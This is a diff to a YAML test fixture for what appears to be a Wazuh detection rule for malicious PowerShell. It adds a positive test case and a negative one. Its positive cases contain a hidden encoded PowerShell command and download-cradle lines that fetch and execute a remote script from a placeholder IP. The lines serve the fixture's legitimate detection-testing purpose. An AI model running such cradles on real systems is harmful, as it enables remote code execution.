@@ -3,6 +3,10 @@ positive:
     event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"}}
   - name: download cradle
     event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: "powershell IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')"}}
+  - name: script block log with a download cradle (4104)
+    event: {sensor: wazuh, category: host, kind: alert, details: {event_code: 4104, script_block: "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')"}}
 negative:
   - name: plain PowerShell script
     event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: "powershell.exe -ExecutionPolicy Bypass -File C:\\Scripts\\backup.ps1"}}
+  - name: an ordinary script block
+    event: {sensor: wazuh, category: host, kind: alert, details: {event_code: 4104, script_block: 'Get-ChildItem C:\Logs | Remove-Item'}}
